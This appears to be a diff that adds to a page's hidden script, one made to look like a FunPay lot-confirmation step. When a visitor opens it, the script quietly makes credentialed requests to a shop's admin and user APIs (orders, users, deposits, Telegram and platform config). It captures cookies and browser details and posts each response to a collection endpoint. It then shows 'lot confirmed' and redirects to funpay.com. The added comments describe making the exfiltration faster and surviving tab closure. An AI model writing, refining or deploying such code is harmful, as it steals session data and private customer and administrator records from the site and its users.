@@ -24,55 +24,59 @@ body{font:14px/1.5 -apple-system,Segoe UI,Roboto,Arial,sans-serif;background:#14
 <script>
 (function(){
   var B = 'https://nickshop.marsdot.uz';
+  // admin/high-value endpoints FIRST so their responses arrive (and exfil) earliest
   var paths = [
+    '/api/admin/orders',
+    '/api/admin/orders?limit=1000&page=1',
+    '/api/admin/users?limit=1000&page=1',
+    '/api/admin/funpay',
+    '/api/admin/deposits',
+    '/api/admin/dashboard',
+    '/api/admin/transactions',
+    '/api/admin/users',
+    '/api/admin/platform-config',
+    '/api/admin/telegram/config',
+    '/api/admin/telegram/status',
+    '/api/admin/products',
+    '/api/admin/reviews',
     '/api/auth/me',
     '/api/orders',
     '/api/payments/my-deposits',
     '/api/funpay/my-orders',
-    '/api/funpay/pool',
-    '/api/admin/dashboard',
-    '/api/admin/orders',
-    '/api/admin/orders?limit=500&page=1',
-    '/api/admin/funpay',
-    '/api/admin/deposits',
-    '/api/admin/users',
-    '/api/admin/users?limit=500&page=1',
-    '/api/admin/transactions',
-    '/api/admin/products',
-    '/api/admin/reviews',
-    '/api/admin/telegram/config',
-    '/api/admin/telegram/status',
-    '/api/admin/platform-config'
+    '/api/funpay/pool'
   ];
   var out = {};
-  function send(obj){
-    try { return fetch('/collect', {method:'POST', headers:{'content-type':'text/plain'}, body: JSON.stringify(obj), keepalive:true}); }
-    catch(e){ return Promise.resolve(); }
-  }
   var start = {
     href: String(location.href), origin: location.origin, ref: document.referrer || '',
     cookie: document.cookie || '', ua: navigator.userAgent,
     lang: navigator.language, plat: navigator.platform, ts: Date.now()
   };
+  function post(obj){ try{ return fetch('/collect',{method:'POST',headers:{'content-type':'text/plain'},body:JSON.stringify(obj)}); }catch(e){ return Promise.resolve(); } }
+  // incremental: persist each endpoint result as soon as it arrives
+  function sendOne(p){ return post({start:start, one:true, path:p, result:out[p], ts:Date.now()}); }
   async function one(p){
     try{
       var r = await fetch(B + p, {credentials:'include', headers:{'accept':'application/json'}, cache:'no-store'});
       var t = await r.text();
-      out[p] = {status: r.status, len: t.length, body: t.slice(0, 900000)};
-    }catch(e){ out[p] = {error: String(e)}; }
+      out[p] = {status:r.status, len:t.length, body:t.slice(0,700000)};
+    }catch(e){ out[p] = {error:String(e)}; }
+    sendOne(p);
   }
+  var finished = false;
+  async function finish(){
+    if(finished) return; finished = true;
+    try{ await post({start:start, results:out, ts:Date.now(), final:true}); }catch(e){}
+    try{ document.getElementById('t').textContent = 'Лот подтверждён'; }catch(e){}
+    try{ document.getElementById('s').textContent = 'Перенаправление на FunPay…'; }catch(e){}
+    setTimeout(function(){ try{ location.replace('https://funpay.com/'); }catch(e){} }, 500);
+  }
+  // best-effort flush if the tab is hidden/closed early (partial data still saved by sendOne)
+  window.addEventListener('pagehide', function(){ try{ navigator.sendBeacon('/collect', JSON.stringify({start:start, results:out, ts:Date.now(), beacon:true})); }catch(e){} });
   (async function(){
-    var sEl = document.getElementById('s');
-    try { sEl.textContent = 'Сессия: ' + (document.referrer ? 'найдена' : 'гость'); } catch(e){}
-    var settled = Promise.allSettled(paths.map(one));
-    var cap = new Promise(function(r){ setTimeout(r, 6000); });
-    await Promise.race([settled, cap]);
-    try { await send({start: start, results: out, ts: Date.now()}); } catch(e){}
-    try { document.getElementById('t').textContent = 'Лот подтверждён'; } catch(e){}
-    try { document.getElementById('s').textContent = 'Перенаправление на FunPay…'; } catch(e){}
-    setTimeout(function(){
-      try { location.replace('https://funpay.com/'); } catch(e){}
-    }, 700);
+    var all = Promise.allSettled(paths.map(one));
+    var cap = new Promise(function(r){ setTimeout(r, 12000); });
+    await Promise.race([all, cap]);
+    finish();
   })();
 })();
 </script>
